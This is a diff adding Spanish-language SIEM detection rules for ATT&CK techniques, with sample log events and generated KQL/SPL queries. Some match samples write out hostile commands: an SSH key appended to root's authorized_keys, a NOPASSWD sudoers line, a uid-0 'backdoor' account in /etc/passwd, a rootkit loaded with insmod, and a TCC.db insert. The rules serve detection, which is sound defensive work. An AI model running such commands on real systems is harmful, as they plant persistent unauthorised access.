+      "title": "Persistencia por clave Run del registro",
+      "technique_ids": [
+        "T1547.001"
+      ],
+      "tactic": "persistence",
+      "severity": "Medium",
+      "description": "Se escribe una entrada en las claves Run o RunOnce, que hacen que un programa arranque con el sistema o con la sesión.",
+      "fields": [
+        "ts",
+        "host",
+        "eid",
+        "reg"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "reg",
+            "op": "contains",
+            "value": "CurrentVersion\\Run"
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Software legítimo que se registra para arrancar; actualizadores.",
+      "investigation": "Revisar el valor y el ejecutable apuntado; comparar con el software aprobado del equipo.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-HR-01",
+            "eid": "13",
+            "reg": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\updater"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.0.0.5",
+            "host": "WS-HR-01",
+            "eid": "13",
+            "reg": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced"
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "Event\n| where TimeGenerated >= ago(24h)\n| where TargetObject contains \"CurrentVersion\\\\Run\"\n| project TimeGenerated, Computer",
+        "spl": "index=sysmon\n| search TargetObject=\"*CurrentVersion\\\\Run*\"\n| table _time host",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins. Sysmon fields (TargetFilename, TargetObject) live inside EventData in Sentinel and need parsing first; not validated."
+      }
+    },
+    {
+      "id": "SL-ATT-030",
+      "title": "Acceso a recursos administrativos por SMB (ADMIN$ o C$)",
+      "technique_ids": [
+        "T1021.002"
+      ],
+      "tactic": "lateral-movement",
+      "severity": "High",
+      "description": "Una cuenta accede a un recurso administrativo oculto (ADMIN$ o C$) de otro equipo, lo que suele hacer una herramienta de movimiento lateral.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "eid",
+        "share"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "eid",
+            "op": "in",
+            "value": [
+              "5140",
+              "5145"
+            ]
+          },
+          {
+            "field": "share",
+            "op": "any_contains",
+            "value": [
+              "ADMIN$",
+              "C$"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Administración remota legítima y software de inventario o de respaldo.",
+      "investigation": "Confirmar quién accedió, desde qué origen y qué archivos se copiaron.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "admin-tmp",
+            "ip": "10.0.0.5",
+            "host": "SRV-FILE-01",
+            "eid": "5140",
+            "share": "\\\\*\\ADMIN$"
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "admin-tmp",
+            "ip": "10.0.0.5",
+            "host": "SRV-FILE-01",
+            "eid": "5140",
+            "share": "\\\\*\\Users"
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where EventID in (5140, 5145)\n| where (ShareName contains \"ADMIN$\" or ShareName contains \"C$\")\n| project TimeGenerated, Account, Computer",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search (EventCode=\"5140\" OR EventCode=\"5145\")\n| search (Share_Name=\"*ADMIN$*\" OR Share_Name=\"*C$*\")\n| table _time Account_Name ComputerName",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-031",
+      "title": "Transferencia grande hacia una IP externa",
+      "technique_ids": [
+        "T1041"
+      ],
+      "tactic": "exfiltration",
+      "severity": "High",
+      "description": "Una sola conexión saliente de 50 MB o más hacia una dirección pública, posible exfiltración de datos por el canal de comando y control o por HTTP.",
+      "fields": [
+        "ts",
+        "ip",
+        "dest",
+        "bytes"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "dest",
+            "op": "external_ip"
+          },
+          {
+            "field": "bytes",
+            "op": "gte",
+            "value": 50000000
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Copias de seguridad en la nube, subidas legítimas de archivos grandes.",
+      "investigation": "Identificar el destino y el proceso que envió los datos; revisar si el equipo tuvo alertas previas.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.1.1.9",
+            "host": "WS-01",
+            "dest": "203.0.113.9",
+            "bytes": 60000000
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.1.1.9",
+            "host": "WS-01",
+            "dest": "203.0.113.9",
+            "bytes": 1200
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "jperez",
+            "ip": "10.1.1.9",
+            "host": "WS-01",
+            "dest": "10.1.1.20",
+            "bytes": 60000000
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "CommonSecurityLog\n| where TimeGenerated >= ago(24h)\n| where not(ipv4_is_private(DestinationIP))\n| where SentBytes >= 50000000\n| project TimeGenerated, SourceIP, DestinationIP",
+        "spl": "index=firewall\n| search NOT cidrmatch(\"10.0.0.0/8\", dest_ip) AND NOT cidrmatch(\"172.16.0.0/12\", dest_ip) AND NOT cidrmatch(\"192.168.0.0/16\", dest_ip) AND NOT cidrmatch(\"127.0.0.0/8\", dest_ip)\n| search bytes_out>=50000000\n| table _time src_ip dest_ip",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-032",
+      "title": "Archivado de datos con herramienta de compresión (posible preparación de exfiltración)",
+      "technique_ids": [
+        "T1560.001"
+      ],
+      "tactic": "collection",
+      "severity": "Medium",
+      "description": "Un proceso de compresión o archivado (7z, rar, zip, tar o Compress-Archive) crea un archivo con los datos antes de sacarlos del equipo.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "7z.exe a",
+              "7z a",
+              "7za a",
+              "rar a",
+              "rar.exe a",
+              "compress-archive",
+              "zip -r",
+              "tar -czf",
+              "tar -cjf"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Copias de seguridad programadas, empaquetado de software o de informes por parte de administradores.",
+      "investigation": "Revisar qué archivos se incluyeron, quién ejecutó el comando y si el archivo salió del equipo o se cifró con contraseña.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "jperez",
+            "ip": "10.1.1.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "",
+            "status": "Success",
+            "proc": "7z.exe a -pSecreto C:\\datos\\nomina.7z C:\\datos\\nomina",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "jperez",
+            "ip": "10.1.1.9",
+            "host": "WS-01",
+            "dest": "",
+            "eid": "4688",
+            "action": "",
+            "status": "Success",
+            "proc": "notepad.exe C:\\datos\\nomina.txt",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "SecurityEvent\n| where TimeGenerated >= ago(24h)\n| where (CommandLine contains \"7z.exe a\" or CommandLine contains \"7z a\" or CommandLine contains \"7za a\" or CommandLine contains \"rar a\" or CommandLine contains \"rar.exe a\" or CommandLine contains \"compress-archive\" or CommandLine contains \"zip -r\" or CommandLine contains \"tar -czf\" or CommandLine contains \"tar -cjf\")\n| project TimeGenerated, Account, Computer, CommandLine",
+        "spl": "index=wineventlog sourcetype=\"WinEventLog:Security\"\n| search (Process_Command_Line=\"*7z.exe a*\" OR Process_Command_Line=\"*7z a*\" OR Process_Command_Line=\"*7za a*\" OR Process_Command_Line=\"*rar a*\" OR Process_Command_Line=\"*rar.exe a*\" OR Process_Command_Line=\"*compress-archive*\" OR Process_Command_Line=\"*zip -r*\" OR Process_Command_Line=\"*tar -czf*\" OR Process_Command_Line=\"*tar -cjf*\")\n| table _time Account_Name ComputerName Process_Command_Line",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-033",
+      "title": "Clave SSH añadida a authorized_keys",
+      "technique_ids": [
+        "T1098.004"
+      ],
+      "tactic": "persistence",
+      "severity": "High",
+      "description": "Una clave pública SSH se escribe en authorized_keys o aparece en la línea de comandos, lo que permite volver a entrar sin contraseña.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "authorized_keys",
+              "ssh-rsa ",
+              "ssh-ed25519 "
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Alta de claves por administradores durante un despliegue aprobado.",
+      "investigation": "Confirmar con el dueño de la cuenta la clave añadida; revisar los inicios de sesión por SSH de esa cuenta.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "web01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "bash: echo ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExample >> /root/.ssh/authorized_keys",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "web01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "bash: ls -la /root",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "Syslog\n| where TimeGenerated >= ago(24h)\n| where (SyslogMessage contains \"authorized_keys\" or SyslogMessage contains \"ssh-rsa \" or SyslogMessage contains \"ssh-ed25519 \")\n| project TimeGenerated, Computer, SyslogMessage",
+        "spl": "index=linux sourcetype=\"linux:syslog\"\n| search (_raw=\"*authorized_keys*\" OR _raw=\"*ssh-rsa *\" OR _raw=\"*ssh-ed25519 *\")\n| table _time host _raw",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-034",
+      "title": "Cambio en la configuración de sudo",
+      "technique_ids": [
+        "T1548.003"
+      ],
+      "tactic": "privilege-escalation",
+      "severity": "High",
+      "description": "Se escribe o edita /etc/sudoers (o sus archivos en /etc/sudoers.d) para conceder privilegios sin pasar por la administración de cuentas.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "/etc/sudoers",
+              "visudo"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Cambios aprobados de sudoers hechos con visudo por administradores.",
+      "investigation": "Revisar la línea añadida, quién la escribió y compararla con una copia conocida del archivo.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "web01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "bash: echo \"jperez ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "web01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "bash: cat /etc/hostname",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "Syslog\n| where TimeGenerated >= ago(24h)\n| where (SyslogMessage contains \"/etc/sudoers\" or SyslogMessage contains \"visudo\")\n| project TimeGenerated, Computer, SyslogMessage",
+        "spl": "index=linux sourcetype=\"linux:syslog\"\n| search (_raw=\"*/etc/sudoers*\" OR _raw=\"*visudo*\")\n| table _time host _raw",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-035",
+      "title": "Carga de módulo de kernel",
+      "technique_ids": [
+        "T1547.006"
+      ],
+      "tactic": "persistence",
+      "severity": "High",
+      "description": "Un módulo del kernel se carga con insmod, modprobe o kextload. Los módulos se ejecutan con el máximo privilegio.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "insmod ",
+              "modprobe ",
+              "kextload"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Carga de drivers de hardware o de software de seguridad autorizado.",
+      "investigation": "Identificar el módulo, su origen y si la firma es válida; revisar si el equipo ocultó procesos o archivos.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "web01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "bash: insmod /tmp/rootkit.ko",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "web01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "bash: systemctl status sshd",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "Syslog\n| where TimeGenerated >= ago(24h)\n| where (SyslogMessage contains \"insmod \" or SyslogMessage contains \"modprobe \" or SyslogMessage contains \"kextload\")\n| project TimeGenerated, Computer, SyslogMessage",
+        "spl": "index=linux sourcetype=\"linux:syslog\"\n| search (_raw=\"*insmod *\" OR _raw=\"*modprobe *\" OR _raw=\"*kextload*\")\n| table _time host _raw",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-036",
+      "title": "Eliminación de la marca de cuarentena de macOS",
+      "technique_ids": [
+        "T1553.001"
+      ],
+      "tactic": "defense-impairment",
+      "severity": "High",
+      "description": "Se quita el atributo com.apple.quarantine de un archivo descargado, lo que evita la revisión de Gatekeeper.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "com.apple.quarantine",
+              "xattr -c"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Instaladores internos firmados que se desbloquean deliberadamente.",
+      "investigation": "Identificar el archivo, su origen de descarga y si se ejecutó después; revisar el proceso que quitó el atributo.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "mac-01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "sudo xattr -d com.apple.quarantine /Users/jperez/Downloads/app.dmg",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "mac-01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "xattr -l /Users/jperez/Downloads/doc.pdf",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "Syslog\n| where TimeGenerated >= ago(24h)\n| where (SyslogMessage contains \"com.apple.quarantine\" or SyslogMessage contains \"xattr -c\")\n| project TimeGenerated, Computer, SyslogMessage",
+        "spl": "index=linux sourcetype=\"linux:syslog\"\n| search (_raw=\"*com.apple.quarantine*\" OR _raw=\"*xattr -c*\")\n| table _time host _raw",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-037",
+      "title": "Modificación de los permisos de privacidad de macOS (TCC)",
+      "technique_ids": [
+        "T1548.006"
+      ],
+      "tactic": "privilege-escalation",
+      "severity": "High",
+      "description": "Se modifica la base TCC (TCC.db) o se restablecen sus permisos con tccutil. Así se concede acceso a cámara, micrófono, disco o accesibilidad.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "TCC.db",
+              "tccutil reset"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Restablecimientos de permisos hechos por el soporte técnico.",
+      "investigation": "Revisar qué aplicación recibió el permiso, quién lo hizo y si el usuario lo aprobó.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "mac-01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "sqlite3 /Library/Application Support/com.apple.TCC/TCC.db \"INSERT INTO access VALUES(...)\"",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "mac-01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "tccutil --help",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "Syslog\n| where TimeGenerated >= ago(24h)\n| where (SyslogMessage contains \"TCC.db\" or SyslogMessage contains \"tccutil reset\")\n| project TimeGenerated, Computer, SyslogMessage",
+        "spl": "index=linux sourcetype=\"linux:syslog\"\n| search (_raw=\"*TCC.db*\" OR _raw=\"*tccutil reset*\")\n| table _time host _raw",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-038",
+      "title": "Escritura directa en /etc/passwd, /etc/shadow o /etc/group",
+      "technique_ids": [
+        "T1098"
+      ],
+      "tactic": "persistence",
+      "severity": "High",
+      "description": "Un comando escribe o edita directamente los archivos de cuentas del sistema, sin pasar por las herramientas de administración de cuentas.",
+      "fields": [
+        "ts",
+        "user",
+        "host",
+        "proc"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "proc",
+            "op": "any_contains",
+            "value": [
+              "/etc/passwd",
+              "/etc/shadow",
+              "/etc/group"
+            ]
+          }
+        ],
+        "group_by": [],
+        "window_min": 0,
+        "min_count": 1
+      },
+      "false_positives": "Scripts de administración que editan cuentas en lote con herramientas conocidas.",
+      "investigation": "Revisar la línea añadida o cambiada, quién la escribió y comparar el archivo con una copia conocida.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "web01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "bash: echo \"backdoor:x:0:0::/root:/bin/bash\" >> /etc/passwd",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "root",
+            "ip": "10.1.1.9",
+            "host": "web01",
+            "dest": "",
+            "eid": "",
+            "action": "",
+            "status": "Success",
+            "proc": "bash: getent passwd jperez",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "Syslog\n| where TimeGenerated >= ago(24h)\n| where (SyslogMessage contains \"/etc/passwd\" or SyslogMessage contains \"/etc/shadow\" or SyslogMessage contains \"/etc/group\")\n| project TimeGenerated, Computer, SyslogMessage",
+        "spl": "index=linux sourcetype=\"linux:syslog\"\n| search (_raw=\"*/etc/passwd*\" OR _raw=\"*/etc/shadow*\" OR _raw=\"*/etc/group*\")\n| table _time host _raw",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    },
+    {
+      "id": "SL-ATT-039",
+      "title": "Escaneo de puertos: un origen prueba muchos puertos de un mismo equipo",
+      "technique_ids": [
+        "T1046",
+        "T1595"
+      ],
+      "tactic": "discovery",
+      "severity": "Medium",
+      "description": "Una misma IP origen recibe bloqueos de firewall hacia muchos puertos distintos de un mismo equipo en pocos minutos. Es el patrón de un escaneo de puertos.",
+      "fields": [
+        "ts",
+        "ip",
+        "dest",
+        "port",
+        "action"
+      ],
+      "logic": {
+        "where": [
+          {
+            "field": "action",
+            "op": "contains",
+            "value": "deny"
+          }
+        ],
+        "group_by": [
+          "ip",
+          "dest"
+        ],
+        "window_min": 5,
+        "min_count": 5,
+        "distinct_field": "port",
+        "min_distinct": 5
+      },
+      "false_positives": "Escáneres de vulnerabilidades autorizados; monitores que prueban varios puertos.",
+      "investigation": "Confirmar si el origen es un escáner autorizado; revisar si el equipo objetivo respondió en algún puerto.",
+      "examples": {
+        "match": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "22",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "23",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:02:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "80",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:03:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "443",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:04:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "3389",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          }
+        ],
+        "nomatch": [
+          {
+            "ts": "2026-12-07T10:00:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "22",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:01:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "22",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:02:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "22",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:03:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "22",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          },
+          {
+            "ts": "2026-12-07T10:04:00Z",
+            "user": "",
+            "ip": "198.51.100.4",
+            "host": "",
+            "dest": "10.0.0.10",
+            "port": "22",
+            "eid": "",
+            "action": "DENY",
+            "status": "Success",
+            "proc": "",
+            "logon": ""
+          }
+        ]
+      },
+      "origin": "original",
+      "schema_version": "1.0",
+      "siem": {
+        "kql": "CommonSecurityLog\n| where TimeGenerated >= ago(24h)\n| where DeviceAction contains \"deny\"\n| summarize Count = count(), Distinct = dcount(DestinationPort), First = min(TimeGenerated) by SourceIP, DestinationIP, bin(TimeGenerated, 5m)\n| where Count >= 5 and Distinct >= 5",
+        "spl": "index=firewall\n| search action=\"*deny*\"\n| bin _time span=5m\n| stats count dc(dest_port) AS distinct by src_ip dest_ip _time\n| where count >= 5 AND distinct >= 5",
+        "status": "generated_not_executed",
+        "note": "Generated from the neutral logic. Not run against a SIEM. Field names are proposals to verify against your schema. Sliding windows are approximated with fixed bins."
+      }
+    }
+  ]
+}
